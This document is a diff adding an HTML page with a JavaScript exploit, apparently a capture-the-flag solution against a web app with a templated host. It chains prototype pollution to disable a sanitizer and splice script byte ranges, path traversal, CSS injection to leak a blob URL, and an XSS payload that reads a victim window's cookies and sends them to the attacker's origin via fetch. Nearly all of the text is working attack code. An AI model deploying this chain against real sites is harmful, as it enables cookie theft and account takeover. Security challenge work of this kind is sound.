@@ -1,0 +1,51 @@
+<script>
+  const ranges = [
+    "0-2634",
+    // Cut out AD_SERVER declaration
+    "2741-3672",
+    // Cut out iframe sandbox
+    "3800-"
+  ];
+
+  function sleep(ms) {
+    return new Promise(r => setTimeout(r, ms))
+  }
+
+  (async () => {
+    w = window.open("{{ host }}/#" + new URLSearchParams({
+      html: `<style>@import "${location.origin}/style";</style>
+    <div x-ad="../?"></div>`,  // Path traversal to embed `/`. CSS injection for leaking blob
+      "__proto__[headers][Range]": `bytes=${ranges}`,  // Extract specific ranges to modify JS code
+      "__proto__[sanitizer][x]": "x"  // Disable sanitizer
+    }).toString().replaceAll('+', '%20'));
+
+    // Poll for CSS injection to complete
+    let leaked;
+    while (true) {
+      await sleep(1000);
+      leaked = await fetch("/leaked").then(r => r.text());
+      if (leaked.length === 36) {
+        break;
+      }
+    }
+
+    console.log(leaked);
+
+    const js = `\
+if (top.xss) throw new Error("Already started");
+top.xss = true;
+w = window.open(location.origin);
+setTimeout(() => {
+  console.log(w.document.cookie);
+  fetch("${location.origin}/flag?"+w.document.cookie);
+}, 1000);`;
+    const blob = `blob:{{ host }}/${leaked}#` + new URLSearchParams({
+      "__proto__[AD_SERVER]": `data:text/html,<script>${js}<\/script>`,
+      "__proto__[sanitizer][x]": "x"
+    }).toString().replaceAll('+', '%20');
+    location.href = "{{ host }}/#" + new URLSearchParams({
+      html: `<meta http-equiv=refresh content="0;${blob}">`,
+      "__proto__[sanitizer][x]": "x"
+    }).toString().replaceAll('+', '%20');
+  })();
+</script>
